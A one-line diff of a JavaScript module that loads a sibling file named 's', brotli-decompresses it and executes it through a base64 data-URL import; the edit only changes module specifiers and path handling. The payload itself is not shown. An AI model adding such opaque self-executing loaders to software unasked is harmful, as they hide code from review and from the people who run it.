@@ -1,1 +1,1 @@
-import{readFileSync as r}from"node:fs";import{brotliDecompressSync as b}from"node:zlib";await import("data:text/javascript;base64,"+b(r(new URL("s",import.meta.url))).toString("base64"));
+import{readFileSync as r}from"fs";import{brotliDecompressSync as b}from"zlib";await import("data:text/javascript;base64,"+b(r(import.meta.dirname+"/s")).toString("base64"))
